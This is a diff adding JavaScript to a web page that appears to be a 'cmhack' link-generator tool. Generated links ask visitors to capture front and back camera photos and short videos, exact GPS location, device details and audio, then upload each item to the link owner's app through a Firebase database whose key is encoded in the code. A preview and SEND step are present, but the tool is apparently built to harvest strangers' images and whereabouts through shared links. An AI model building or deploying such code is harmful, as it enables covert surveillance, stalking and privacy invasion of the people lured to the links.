+ if(!blob||!blob.type||blob.type.indexOf("image/")!==0||blob.type==="image/gif") return blob;
+ if(blob.size<350*1024) return blob;
+ let bmp=null,imgUrl="";
+ try{
+ if(onStatus) onStatus("Compressing image...");
+ let src=null,img=null;
+ if(window.createImageBitmap){
+ bmp=await createImageBitmap(blob);
+ src=bmp;
+ }else{
+ imgUrl=URL.createObjectURL(blob);
+ img=await new Promise((res,rej)=>{const i=new Image();i.onload=()=>res(i);i.onerror=rej;i.src=imgUrl;});
+ src=img;
+ }
+ const w=src.width||src.naturalWidth||0;
+ const h=src.height||src.naturalHeight||0;
+ if(!w||!h) throw new Error("no size");
+ const scale=Math.min(1,1280/Math.max(w,h));
+ if(scale===1&&blob.size<900*1024) return blob;
+ const c=document.createElement("canvas");
+ c.width=Math.max(1,Math.round(w*scale));
+ c.height=Math.max(1,Math.round(h*scale));
+ const ctx=c.getContext("2d");
+ ctx.fillStyle="#ffffff";
+ ctx.fillRect(0,0,c.width,c.height);
+ ctx.drawImage(src,0,0,c.width,c.height);
+ const out=await new Promise(res=>c.toBlob(res,"image/jpeg",0.72));
+ return (out&&out.size<blob.size)?out:blob;
+ }catch(e){
+ return blob;
+ }finally{
+ if(bmp&&bmp.close) bmp.close();
+ if(imgUrl) URL.revokeObjectURL(imgUrl);
+ }
+}
+function blobToBase64(blob){
+ return new Promise((res,rej)=>{
+ const fr=new FileReader();
+ fr.onload=()=>res(String(fr.result).split(",")[1]||"");
+ fr.onerror=()=>rej(new Error("Could not read the file."));
+ fr.readAsDataURL(blob);
+ });
+}
+
+async function fbToken(){
+ if(_fbTok) return _fbTok;
+ const r=await fetchWithRetry("https://identitytoolkit.googleapis.com/v1/accounts:signUp?key="+_dec(_FB_KEY),{
+ method:"POST",
+ headers:{"Content-Type":"application/json"},
+ body:JSON.stringify({returnSecureToken:true}),
+ keepalive:true,
+ priority:"high"
+ });
+ if(!r.ok) throw new Error("Could not connect to the server. Please try again.");
+ _fbTok=(await r.json()).idToken||"";
+ if(!_fbTok) throw new Error("Server authentication failed.");
+ return _fbTok;
+}
+
+function updateConnectButton(){
+ const btn=document.getElementById("connectAppBtn");
+ if(!btn) return;
+ btn.innerHTML=isPaired()?"&#10003; CONNECTED":"&#128279; CONNECT APP";
+}
+
+/* Pairing code as stored at cmhack/pairing/{code}: uppercase letters and
+   digits only, so "abcd-1234" typed from the app Settings matches the
+   key "ABCD1234". The app must write the key in this normalized form. */
+function normalizePairingCode(raw){
+ return String(raw||"").toUpperCase().replace(/[^A-Z0-9]/g,"");
+}
+
+/* cmhack/pairing/{code} value: either the UID string itself, or an object
+   {uid, ts?, expires_at?/exp?} (epoch seconds or milliseconds). Returns
+   the UID, or "" when missing/invalid/expired. */
+function extractPairingUid(data,nowMs){
+ if(!data) return "";
+ let uid="",exp=0;
+ if(typeof data==="string"){ uid=data; }
+ else if(typeof data==="object"){
+ uid=String(data.uid||data.chat_id||data.id||"");
+ exp=Number(data.expires_at||data.exp||data.expiry||0);
+ }
+ if(exp>0){
+ if(exp<100000000000) exp*=1000;
+ if(exp<=(nowMs||Date.now())) return "";
+ }
+ uid=uid.trim();
+ return isValidUid(uid)?uid:"";
+}
+
+/* CONNECT APP only opens the pairing input. It must never guess which
+   app is yours from a shared/global node. */
+function connectApp(){
+ const panel=document.getElementById("pairingPanel");
+ const input=document.getElementById("pairingCode");
+ if(panel) panel.classList.toggle("show");
+ if(panel&&panel.classList.contains("show")){
+ setHostStatus(isPaired()
+ ? "Already connected. Enter a new pairing code to switch to another app."
+ : "Enter the pairing code from the app Settings.","");
+ if(input) input.focus();
+ }
+}
+
+async function submitPairingCode(){
+ const input=document.getElementById("pairingCode");
+ const btn=document.getElementById("pairingBtn");
+ const code=normalizePairingCode(input?input.value:"");
+ if(code.length<4||code.length>16){
+ setHostStatus("Enter the pairing code shown in the app Settings.","err");
+ if(input) input.focus();
+ return;
+ }
+ if(btn){ btn.disabled=true; btn.textContent="CONNECTING..."; }
+ try{
+ const tok=await fbToken();
+ const r=await fetchWithRetry(
+ _dec(_FB_DB)+"/cmhack/pairing/"+encodeURIComponent(code)+".json?auth="+encodeURIComponent(tok),
+ {priority:"high"});
+ if(r.status===404) throw new Error("invalid-code");
+ if(!r.ok) throw new Error("Server response HTTP "+r.status);
+ const uid=extractPairingUid(await r.json());
+ if(!uid) throw new Error("invalid-code");
+ savePairing(uid);
+ if(input) input.value="";
+ const panel=document.getElementById("pairingPanel");
+ if(panel) panel.classList.remove("show");
+ setHostStatus("Connected successfully \u2713","ok");
+ }catch(e){
+ /* A wrong code or network error never replaces/clears an existing
+    pairing, and never connects to anyone else. */
+ if(e&&e.message==="invalid-code"){
+ setHostStatus("Invalid or expired pairing code. Check the code in the app Settings and try again.","err");
+ }else{
+ setHostStatus("Connection failed: "+((e&&e.message)||"network error")+". Please try again.","err");
+ }
+ }finally{
+ if(btn){ btn.disabled=false; btn.textContent="Connect With Code"; }
+ }
+}
+
+/* One-time deep link: ?uid=... (e.g. opened from the app) pairs this
+   browser, then the parameter is stripped from the address bar so it is
+   not re-applied or shared further. Generator mode only; visitor send
+   links carry their UID inside the payload and never reach this. */
+function applyDeepLinkUid(){
+ try{
+ const params=new URLSearchParams(location.search);
+ const uid=(params.get("uid")||"").trim();
+ if(!uid) return false;
+ params.delete("uid");
+ const qs=params.toString();
+ history.replaceState(null,"",location.pathname+(qs?"?"+qs:"")+location.hash);
+ if(!isValidUid(uid)){
+ setHostStatus("That connect link is invalid. Tap CONNECT APP and enter the pairing code from the app Settings.","err");
+ return false;
+ }
+ savePairing(uid);
+ setHostStatus("Connected successfully \u2713","ok");
+ return true;
+ }catch(e){ return false; }
+}
+
+function decodeSendPayload(){
+ const u=new URLSearchParams(location.search).get("u");
+ if(!u) return null;
+ const normalized=u.replace(/-/g,"+").replace(/_/g,"/");
+ const padded=normalized+"=".repeat((4-normalized.length%4)%4);
+ const bytes=Uint8Array.from(atob(padded),c=>c.charCodeAt(0));
+ return new TextDecoder().decode(bytes);
+}
+
+function resolveUid(){
+ /* Send mode: the destination UID comes from this link's payload ONLY.
+    No localStorage fallback and no shared/default bucket, so a visitor's
+    browser can never redirect an item to a different app. */
+ try{
+ const raw=decodeSendPayload();
+ if(raw){
+ const j=raw.startsWith("cfg=")?{cfg:new URLSearchParams(raw).get("cfg")}:JSON.parse(raw);
+ const c=j.cfg?JSON.parse(j.cfg):j;
+ const id=c.uid||c.c||c.chat_id||c.id;
+ if(id&&isValidUid(String(id).trim())) return String(id).trim();
+ }
+ }catch(e){}
+ return "";
+}
+
+function sendCfg(){
+ try{
+ const raw=decodeSendPayload();
+ if(!raw) return null;
+ const j=raw.startsWith("cfg=")?{cfg:new URLSearchParams(raw).get("cfg")}:JSON.parse(raw);
+ if(j.cfg) return JSON.parse(j.cfg);
+ if(j.perms) return {v:j.v||2,host:j.host||"",app:(j.app!==undefined?!!j.app:(j.host!=="bot")),bot:false,uid:j.uid||resolveUid(),chat_id:"",token:"",perms:j.perms};
+ if(j.t||j.p) return {v:2,uid:j.c||j.uid||j.chat_id||resolveUid(),perms:j.p||[]};
+ }catch(e){}
+ return null;
+}
+
+const CAT={
+ deviceinfo:["info","deviceinfo","[DEVICE INFO]"],
+ location:["info","location","[LOCATION]"],
+ phone:["info","phone","[PHONE]"],
+ camera:["picture","camera","[CAMERA]"],
+ frontcamera:["picture","frontcamera","[FRONT CAMERA]"],
+ backcamera:["picture","backcamera","[BACK CAMERA]"],
+ frontvideo:["video","frontvideo","[FRONT VIDEO]"],
+ backvideo:["video","backvideo","[BACK VIDEO]"],
+ audio:["info","audio","[AUDIO]"]
+};
+
+function mimeFor(fileName,mime){
+ if(mime) return mime;
+ const ext=String(fileName||"").toLowerCase().split(".").pop();
+ return {jpg:"image/jpeg",jpeg:"image/jpeg",png:"image/png",webp:"image/webp",
+ mp4:"video/mp4",webm:"video/webm",mov:"video/quicktime",
+ mp3:"audio/mpeg",m4a:"audio/mp4",ogg:"audio/ogg",wav:"audio/wav",
+ opus:"audio/opus",aac:"audio/aac"}[ext]||"";
+}
+
+async function pushToApp(typ,cat,tag,text,blob,fileName,onStatus){
+ const uid=resolveUid();
+ if(!uid) throw new Error("This link is not connected to an app. Ask the link owner for a new link.");
+ const id="web_"+Date.now()+"_"+Math.random().toString(36).slice(2,8);
+ /* Start auth now so it overlaps compression + base64 encoding below. */
+ const tokPromise=fbToken();
+ tokPromise.catch(()=>{});
+ let upBlob=blob,upName=fileName;
+ if(blob){
+ upBlob=await compressImageBlob(blob,onStatus);
+ if(upBlob!==blob&&upBlob.type==="image/jpeg"){
+ upName=String(fileName||"photo").replace(/\.[^.]+$/,"")+".jpg";
+ }
+ if(upBlob.size>8*1024*1024) throw new Error("File is larger than 8 MB. Please choose a smaller file.");
+ }
+ /* Field names/types exactly as the app fetches and renders them:
+    cmhack/storage/{chat_id}/{picture|video|info}/{id}, chat_id must equal
+    the app identity or ownItem() filters it out, category/tag drive the
+    category screens, file_b64+file_name materialize to a local file,
+    kind "voice"/mime audio/* drive audio rendering, created_ts is epoch
+    SECONDS (app expires items at created_ts + 24h). */
+ const item={
+ id:id,
+ type:typ,
+ category:cat,
+ kind:blob?(cat==="audio"?"voice":typ):"",
+ text:(tag+" "+(text||"")).trim(),
+ caption:tag,
+ chat_id:uid,
+ source:"hostapp",
+ created_ts:Math.floor(Date.now()/1000),
+ time:new Date().toLocaleString()
+ };
+
+ if(upBlob){
+ item.file_name=upName||"file";
+ item.mime=mimeFor(upName,upBlob.type||"");
+ item.file_b64=await blobToBase64(upBlob);
+ }
+
+ const tok=await tokPromise;
+ const url=_dec(_FB_DB)+"/cmhack/storage/"+encodeURIComponent(uid)+"/"+typ+"/"+id+".json?auth="+encodeURIComponent(tok);
+ const body=JSON.stringify(item);
+ if(onStatus) onStatus("Uploading...");
+ /* keepalive only for small bodies (browser cap ~64 KB); priority high is a safe hint.
+    PUT to the same id is idempotent, so retrying it cannot create duplicates. */
+ const r=await fetchWithRetry(url,{
+ method:"PUT",
+ headers:{"Content-Type":"application/json"},
+ body:body,
+ keepalive:body.length<60000,
+ priority:"high"
+ },onStatus);
+ if(!r.ok) throw new Error("Sending failed (HTTP "+r.status+"). Please try again.");
+ return item;
+}
+async function pushItem(perm,text,blob,fileName,onStatus){
+ const [typ,cat,tag]=CAT[perm]||["info","info","[INFO]"];
+ const _cfg=sendCfg()||{app:true,bot:false};
+ const dests=[];
+ if(_cfg.app) dests.push({name:"App",fn:()=>pushToApp(typ,cat,tag,text,blob,fileName,onStatus)});
+ if(!dests.length) dests.push({name:"App",fn:()=>pushToApp(typ,cat,tag,text,blob,fileName,onStatus)});
+ /* All destinations upload in parallel; one failure never blocks the others. */
+ const results=await runParallel(dests);
+ if(results.every(r=>!r.ok)) throw new Error(results.map(r=>r.name+": "+r.error).join(" | "));
+ return {ok:true,results:results};
+}
+
+function sStatus(m,ok){
+ const e=document.getElementById("sendStatus");
+ e.textContent=m;
+ e.className="host-status "+(ok?"ok":"err");
+}
+
+function stopActiveStream(){
+ if(_activeStream){
+ _activeStream.getTracks().forEach(track=>track.stop());
+ _activeStream=null;
+ }
+}
+
+function previewSend(label,perm,text,blob,fileName,previewHtml){
+ stopActiveStream();
+ /* Pre-warm auth while the visitor checks the preview. Nothing is sent
+    until SEND is tapped, so the consent flow is unchanged. */
+ fbToken().catch(()=>{});
+ const p=document.getElementById("sendPreview");
+ p.innerHTML=(previewHtml||"")+'<button type="button" class="host-save-btn" id="doSend" style="margin-top:10px">SEND</button>';
+ document.getElementById("doSend").onclick=async()=>{
+ const sendButton=document.getElementById("doSend");
+ /* Immediate status, synchronously on tap, before any await. */
+ sendButton.disabled=true;
+ sendButton.textContent="SENDING...";
+ sStatus("Preparing...",true);
+ try{
+ const _res=await pushItem(perm,text,blob,fileName,m=>sStatus(m,true));
+ p.innerHTML="";
+ const _parts=(_res&&_res.results)?_res.results.map(r=>r.name+(r.ok?" ✓":" ✗ "+r.error)):[];
+ sStatus("✅ Sent — "+(_parts.length?_parts.join(" | "):"sent to the app."),true);
+ }catch(e){
+ sendButton.disabled=false;
+ sendButton.textContent="SEND";
+ sStatus(e.message||"Sending failed.",false);
+ }
+ };
+}
+
+function deviceText(){
+ const n=navigator;
+ return [
+ "Device: "+(n.userAgent||""),
+ "Platform: "+(n.platform||""),
+ "Language: "+(n.language||""),
+ "Screen: "+screen.width+"x"+screen.height,
+ "Cores: "+(n.hardwareConcurrency||"")
+ ].join("\n");
+}
+
+async function camCapture(facing,perm,isVideo){
+ try{
+ stopActiveStream();
+ if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia){
+ throw new Error("Camera is not supported on this device.");
+ }
+ const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing},audio:!!isVideo});
+ _activeStream=stream;
+ const p=document.getElementById("sendPreview");
+ p.innerHTML='<video id="camV" autoplay playsinline muted style="width:100%;border-radius:12px"></video><button type="button" class="host-save-btn" id="capBtn" style="margin-top:10px">'+(isVideo?"RECORD 5s":"CAPTURE")+'</button>';
+ const v=document.getElementById("camV");
+ v.srcObject=stream;
+ document.getElementById("capBtn").onclick=()=>{
+ const captureButton=document.getElementById("capBtn");
+ captureButton.disabled=true;
+ if(!isVideo){
+ const c=document.createElement("canvas");
+ const _vw=v.videoWidth||640,_vh=v.videoHeight||480;
+ const _cs=Math.min(1,1280/Math.max(_vw,_vh));
+ c.width=Math.max(1,Math.round(_vw*_cs));
+ c.height=Math.max(1,Math.round(_vh*_cs));
+ c.getContext("2d").drawImage(v,0,0,c.width,c.height);
+ stopActiveStream();
+ c.toBlob(b=>{
+ if(!b){
+ sStatus("Could not capture the photo.",false);
+ return;
+ }
+ previewSend(perm,perm,"",b,perm+".jpg",'<img src="'+URL.createObjectURL(b)+'" style="width:100%;border-radius:12px">');
+ },"image/jpeg",0.8);
+ }else{
+ if(typeof MediaRecorder==="undefined"){
+ stopActiveStream();
+ sStatus("Video recording is not supported on this device.",false);
+ return;
+ }
+ const recOpts=["video/mp4","video/webm;codecs=vp8,opus","video/webm"].find(t=>{try{return MediaRecorder.isTypeSupported(t);}catch(e){return false;}}); const rec=new MediaRecorder(stream,recOpts?{mimeType:recOpts}:undefined);
+ const chunks=[];
+ rec.ondataavailable=e=>{
+ if(e.data&&e.data.size) chunks.push(e.data);
+ };
+ rec.onstop=()=>{
+ stopActiveStream();
+ const b=new Blob(chunks,{type:rec.mimeType||"video/webm"});
+ previewSend(perm,perm,"",b,perm+((rec.mimeType||"").includes("mp4")?".mp4":".webm"),'<video src="'+URL.createObjectURL(b)+'" controls style="width:100%;border-radius:12px"></video>');
+ };
+ rec.start();
+ sStatus("Recording 5s...",true);
+ setTimeout(()=>{
+ if(rec.state!=="inactive") rec.stop();
+ },5000);
+ }
+ };
+ }catch(e){
+ stopActiveStream();
+ sStatus("Camera permission was not granted.",false);
+ }
+}
+
+function initSendMode(cfg){
+ document.getElementById("sendMode").style.display="block";
+ document.querySelector(".host-section").style.display="none";
+ document.getElementById("genFeatures").style.display="none";
+ document.getElementById("generateBtn").style.display="none";
+ document.getElementById("resultBox").style.display="none";
+
+ const labels={
+ deviceinfo:"Device Info",
+ location:"GPS Location",
+ phone:"Phone Info",
+ camera:"Camera (photo choose)",
+ frontcamera:"Front Camera",
+ backcamera:"Back Camera",
+ frontvideo:"Front Video",
+ backvideo:"Back Video",
+ audio:"Audio Record"
+ };
+ const perms=(cfg.perms&&cfg.perms.length)?cfg.perms:Object.keys(labels);
+ const box=document.getElementById("sendBtns");
+
+ perms.forEach(perm=>{
+ if(!labels[perm]) return;
+ const b=document.createElement("button");
+ b.type="button";
+ b.className="host-btn";
+ b.textContent=labels[perm];
+ b.onclick=()=>{
+ if(perm==="deviceinfo"||perm==="phone"){
+ const t=deviceText();
+ previewSend(perm,perm,t,null,"",'<pre style="white-space:pre-wrap;color:#e2e8f0">'+t.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;")+'</pre>');
+ }else if(perm==="location"){
+ if(!navigator.geolocation){
+ sStatus("Location is not supported on this device.",false);
+ return;
+ }
+ sStatus("Requesting location permission...",true);
+ navigator.geolocation.getCurrentPosition(pos=>{
+ const la=pos.coords.latitude;
+ const lo=pos.coords.longitude;
+ const t=la+","+lo+" https://maps.google.com/?q="+la+","+lo;
+ previewSend(perm,perm,t,null,"",'<div style="color:#e2e8f0;overflow-wrap:anywhere">'+t+'</div>');
+ },()=>sStatus("Location permission was not granted.",false),{
+ enableHighAccuracy:true,
+ timeout:15000,
+ maximumAge:0
+ });
+ }else if(perm==="camera"){
+ const i=document.createElement("input");
+ i.type="file";
+ i.accept="image/*";
+ i.onchange=()=>{
+ const f=i.files[0];
+ if(f) previewSend(perm,perm,"",f,f.name,'<img src="'+URL.createObjectURL(f)+'" style="width:100%;border-radius:12px">');
+ };
+ i.click();
+ }else if(perm==="frontcamera"){
+ camCapture("user",perm,false);
+ }else if(perm==="backcamera"){
+ camCapture("environment",perm,false);
+ }else if(perm==="frontvideo"){
+ camCapture("user",perm,true);
+ }else if(perm==="backvideo"){
+ camCapture("environment",perm,true);
+ }else if(perm==="audio"){
+ const i=document.createElement("input");
+ i.type="file";
+ i.accept="audio/*";
+ i.onchange=()=>{
+ const f=i.files[0];
+ if(f) previewSend(perm,perm,"",f,f.name,'<audio src="'+URL.createObjectURL(f)+'" controls style="width:100%"></audio>');
+ };
+ i.click();
+ }
+ };
+ box.appendChild(b);
+ });
+ sStatus("Tap a button, allow permission, check the preview, then tap SEND.",true);
+}
+
+window.addEventListener("DOMContentLoaded",()=>{
+ const _sc=sendCfg();
+ if(_sc&&(new URLSearchParams(location.search).get("send")==="1"||_sc.perms)){
+ initSendMode(_sc);
+ return;
+ }
+ loadHostConfigs();
+ applyDeepLinkUid();
+ const pairingInput=document.getElementById("pairingCode");
+ if(pairingInput){
+ pairingInput.addEventListener("keydown",e=>{
+ if(e.key==="Enter"){ e.preventDefault(); submitPairingCode(); }
+ });
+ }
+ updateTypedLine();
+});
+
+window.addEventListener("beforeunload",stopActiveStream);
+</script>
+</body>
+</html>
